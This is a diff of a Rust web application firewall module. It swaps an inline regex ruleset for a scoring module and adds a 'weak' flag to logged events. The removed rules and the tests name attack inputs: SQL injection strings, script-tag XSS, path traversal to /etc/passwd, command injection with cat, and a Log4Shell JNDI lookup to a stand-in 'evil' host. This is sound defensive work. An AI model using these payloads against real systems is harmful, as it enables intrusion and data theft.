@@ -1,15 +1,14 @@
 //! Web application firewall: custom rules, rate limiting, a managed ruleset
 //! for common attacks, a JavaScript challenge and the security event log.
 
-use crate::expr::{url_decode, ReqInfo};
+use crate::expr::ReqInfo;
 use crate::store::ZoneSnap;
-use regex::Regex;
 use ring::hmac;
 use serde::{Deserialize, Serialize};
 use std::collections::{HashMap, VecDeque};
 use std::net::IpAddr;
 use std::sync::atomic::{AtomicBool, Ordering};
-use std::sync::{LazyLock, Mutex};
+use std::sync::Mutex;
 use std::time::{Duration, Instant, SystemTime, UNIX_EPOCH};
 
 const MAX_EVENTS: usize = 5000;
@@ -48,6 +47,10 @@ pub struct Event {
     /// The threat score of the client's address (see super::reputation).
     #[serde(default)]
     pub threat: i64,
+    /// A managed rule hit not sure enough to count towards the automatic
+    /// firewall (see super::wafscore::Hit::confident).
+    #[serde(default, skip_serializing_if = "std::ops::Not::not")]
+    pub weak: bool,
 }
 
 /// What the edge should do with a request.
@@ -65,95 +68,10 @@ pub enum Verdict {
 
 // ------------------------------------------------------ managed rules ----
 
-#[derive(Clone, Copy, PartialEq)]
-enum Target {
-    /// Raw and URL-decoded path + query.
-    Uri,
-    /// Uri plus request body.
-    Args,
-    UserAgent,
-    /// Args plus every header value.
-    Everything,
-}
-
-struct Managed {
-    id: &'static str,
-    description: &'static str,
-    target: Target,
-    re: Regex,
-}
-
-static MANAGED: LazyLock<Vec<Managed>> = LazyLock::new(|| {
-    let rule = |id, description, target, pattern: &str| Managed {
-        id,
-        description,
-        target,
-        re: Regex::new(&format!("(?i){pattern}")).expect("managed rule regex"),
-    };
-    vec![
-        rule(
-            "100001",
-            "SQL injection",
-            Target::Args,
-            r"(\bunion\b[\s\S]{0,40}\bselect\b|\bselect\b[\s\S]{1,100}\bfrom\b[\s\S]{1,60}(information_schema|pg_catalog|sysobjects|mysql\.user)|'\s*(or|and)\s*'?\d+'?\s*=\s*'?\d+|\b(sleep|benchmark|pg_sleep)\s*\(\s*\d|\bwaitfor\s+delay\b|;\s*(drop|alter|truncate)\s+(table|database)\b|\bor\s+1\s*=\s*1\b|'\s*;?\s*--(\s|$))",
-        ),
-        rule(
-            "100002",
-            "Cross-site scripting",
-            Target::Args,
-            r"(<script\b|<\s*/\s*script\s*>|javascript:\s*\S|\bon(error|load|click|mouseover|focus|toggle)\s*=\s*\S|<iframe\b|<svg\b[^>]*\bon\w+\s*=|<img\b[^>]*\bon\w+\s*=)",
-        ),
-        rule(
-            "100003",
-            "Path traversal / file inclusion",
-            Target::Args,
-            r"(\.\./|\.\.\\|/etc/(passwd|shadow|hosts)\b|/proc/self/|\bc:\\windows\\|\b(php|file|expect|phar|zip)://)",
-        ),
-        rule(
-            "100004",
-            "Command injection",
-            Target::Args,
-            r"([;|`]\s*(cat|ls|id|whoami|uname|wget|curl|nc|ncat|bash|sh|python\d?|perl|powershell)\b(\s|$|[;|`/-])|&&\s*(cat|ls|id|whoami|uname|wget|curl|nc|bash|sh)\b|\$\(\s*(cat|ls|id|whoami|uname|wget|curl|bash|sh)\b|/bin/(ba)?sh\b|\bcmd\.exe\b)",
-        ),
-        rule(
-            "100005",
-            "Sensitive file probe",
-            Target::Uri,
-            r"(/\.env(\.[\w-]+)?($|\?)|/\.git/|/\.svn/|/\.hg/|/\.aws/|/\.ssh/|/wp-config\.php|/id_rsa\b|/\.htpasswd|/\.DS_Store|/web\.config($|\?)|\.(bak|sql|swp)($|\?))",
-        ),
-        rule(
-            "100006",
-            "Vulnerability scanner",
-            Target::UserAgent,
-            r"(sqlmap|nikto|nessus|acunetix|masscan|zgrab|nuclei|dirbuster|gobuster|wpscan|havij|openvas|w3af)",
-        ),
-        rule("100007", "Log4Shell / JNDI injection", Target::Everything, r"\$\{\s*(jndi\s*:|\$\{|(lower|upper|env|sys|date)\s*:)"),
-    ]
-});
-
-/// First managed rule matching the request, as `(id, description)`.
-pub fn managed_match(info: &ReqInfo, body: Option<&[u8]>) -> Option<(&'static str, &'static str)> {
-    let uri = info.uri();
-    let decoded = url_decode(&uri);
-    let twice = url_decode(&decoded);
-    let body_text = body.map(String::from_utf8_lossy);
-    let body_decoded = body_text.as_deref().map(url_decode);
-    let ua = info.header("user-agent");
-
-    MANAGED
-        .iter()
-        .find(|m| {
-            let hit = |s: &str| m.re.is_match(s);
-            let in_uri = || hit(&uri) || hit(&decoded) || (twice != decoded && hit(&twice));
-            let in_body = || body_text.as_deref().is_some_and(hit) || body_decoded.as_deref().is_some_and(hit);
-            match m.target {
-                Target::Uri => in_uri(),
-                Target::Args => in_uri() || in_body(),
-                Target::UserAgent => hit(ua),
-                Target::Everything => in_uri() || in_body() || info.headers.iter().any(|(_, v)| hit(v)),
-            }
-        })
-        .map(|m| (m.id, m.description))
+/// The managed rule a request trips with the default settings (medium
+/// sensitivity, no exceptions), as `(id, description)`; see super::wafscore.
+pub fn managed_match(info: &ReqInfo, body: Option<&[u8]>) -> Option<(String, String)> {
+    super::wafscore::check(info, body, &crate::items::Settings::default()).map(|h| (h.rule, h.description))
 }
 
 // ---------------------------------------------------------------- waf ----
@@ -325,7 +243,11 @@ impl Waf {
     }
 
     fn log(&self, zone: &ZoneSnap, info: &ReqInfo, ray: &str, source: &'static str, rule: (&str, &str), action: &str) {
-        let event = Event {
+        self.record(Self::event(zone, info, ray, source, rule, action));
+    }
+
+    fn event(zone: &ZoneSnap, info: &ReqInfo, ray: &str, source: &'static str, rule: (&str, &str), action: &str) -> Event {
+        Event {
             ray_id: ray.to_string(),
             occurred_at: crate::store::now(),
             zone_id: zone.zone.id.clone(),
@@ -342,8 +264,8 @@ impl Waf {
             user_agent: info.header("user-agent").chars().take(512).collect(),
             asn: info.asn,
             threat: info.threat,
-        };
-        self.record(event);
+            weak: false,
+        }
     }
 
     /// The origin of a site could not be reached (source `origin`). The
@@ -399,6 +321,7 @@ impl Waf {
             user_agent: String::new(),
             asn: 0,
             threat: 0,
+            weak: false,
         });
     }
 
@@ -682,10 +605,12 @@ impl Waf {
         // 4b. managed ruleset
         let mode = zone.zone.settings.waf.as_str();
         if mode != "off" {
-            if let Some(hit) = managed_match(info, body) {
-                self.log(zone, info, ray, "managed", hit, mode);
+            if let Some(hit) = super::wafscore::check(info, body, &zone.zone.settings) {
+                let mut event = Self::event(zone, info, ray, "managed", (&hit.rule, &hit.description), mode);
+                event.weak = !hit.confident;
+                self.record(event);
                 if mode == "block" {
-                    return Verdict::Block { rule_id: hit.0.to_string() };
+                    return Verdict::Block { rule_id: hit.rule };
                 }
             }
         }
@@ -713,28 +638,31 @@ mod tests {
     #[test]
     fn managed_rules_catch_attacks() {
         let hit = |uri: &str| managed_match(&info(uri), None).map(|m| m.0);
-        assert_eq!(hit("/item?id=1%20UNION%20SELECT%20password%20FROM%20users"), Some("100001"));
-        assert_eq!(hit("/item?id=1'+or+'1'='1"), Some("100001"));
-        assert_eq!(hit("/login?user=admin'--"), Some("100001"));
-        assert_eq!(hit("/s?q=%3Cscript%3Ealert(1)%3C/script%3E"), Some("100002"));
-        assert_eq!(hit("/s?q=%253Cscript%253E"), Some("100002")); // double encoded
-        assert_eq!(hit("/s?q=<img src=x onerror=alert(1)>"), Some("100002"));
-        assert_eq!(hit("/download?file=../../../../etc/passwd"), Some("100003"));
-        assert_eq!(hit("/download?file=..%2f..%2fsecret"), Some("100003"));
-        assert_eq!(hit("/ping?host=8.8.8.8;cat+/etc/hostname"), Some("100004"));
-        assert_eq!(hit("/.env"), Some("100005"));
-        assert_eq!(hit("/.git/config"), Some("100005"));
-        assert_eq!(hit("/backup.sql"), Some("100005"));
-        assert_eq!(hit("/?x=${jndi:ldap://evil/a}"), Some("100007"));
+        assert_eq!(hit("/item?id=1%20UNION%20SELECT%20password%20FROM%20users").as_deref(), Some("100001"));
+        assert_eq!(hit("/item?id=1'+or+'1'='1").as_deref(), Some("100001"));
+        assert_eq!(hit("/login?user=admin'--").as_deref(), Some("100001"));
+        assert_eq!(hit("/s?q=%3Cscript%3Ealert(1)%3C/script%3E").as_deref(), Some("100002"));
+        assert_eq!(hit("/s?q=%253Cscript%253E").as_deref(), Some("100002")); // double encoded
+        assert_eq!(hit("/s?q=<img src=x onerror=alert(1)>").as_deref(), Some("100002"));
+        assert_eq!(hit("/download?file=../../../../etc/passwd").as_deref(), Some("100003"));
+        assert_eq!(hit("/download?file=..%2f..%2fsecret").as_deref(), Some("100003"));
+        assert_eq!(hit("/ping?host=8.8.8.8;cat+/etc/hostname").as_deref(), Some("100004"));
+        assert_eq!(hit("/.env").as_deref(), Some("100005"));
+        assert_eq!(hit("/.git/config").as_deref(), Some("100005"));
+        assert_eq!(hit("/backup.sql").as_deref(), Some("100005"));
+        assert_eq!(hit("/?x=${jndi:ldap://evil/a}").as_deref(), Some("100007"));
 
         let mut scanner = info("/");
         scanner.headers = vec![("user-agent".into(), "sqlmap/1.7".into())];
-        assert_eq!(managed_match(&scanner, None).map(|m| m.0), Some("100006"));
+        assert_eq!(managed_match(&scanner, None).map(|m| m.0).as_deref(), Some("100006"));
         let mut hdr = info("/");
         hdr.headers.push(("x-api-version".into(), "${jndi:ldap://evil/a}".into()));
-        assert_eq!(managed_match(&hdr, None).map(|m| m.0), Some("100007"));
+        assert_eq!(managed_match(&hdr, None).map(|m| m.0).as_deref(), Some("100007"));
         let body = b"comment=%3Cscript%3Ealert(1)%3C%2Fscript%3E";
-        assert_eq!(managed_match(&info("/post"), Some(body)).map(|m| m.0), Some("100002"));
+        let mut form = info("/post");
+        form.headers.push(("content-type".into(), "application/x-www-form-urlencoded".into()));
+        assert_eq!(managed_match(&form, Some(body)).map(|m| m.0).as_deref(), Some("100002"));
+        assert_eq!(managed_match(&info("/post"), Some(body)).map(|m| m.0).as_deref(), Some("100002"), "a form without its content type");
     }
 
     #[test]
@@ -752,10 +680,10 @@ mod tests {
             "/q?expr=1%2B1%3D2&note=it's+fine",
             "/callback?redirect=https://example.com/home",
         ] {
-            assert_eq!(managed_match(&info(uri), None).map(|m| m.0), None, "{uri}");
+            assert_eq!(managed_match(&info(uri), None), None, "{uri}");
         }
         let json = br#"{"name":"O'Brien","bio":"I select the best options from a list; or so I think."}"#;
-        assert_eq!(managed_match(&info("/api"), Some(json)).map(|m| m.0), None);
+        assert_eq!(managed_match(&info("/api"), Some(json)), None);
     }
 
     #[test]
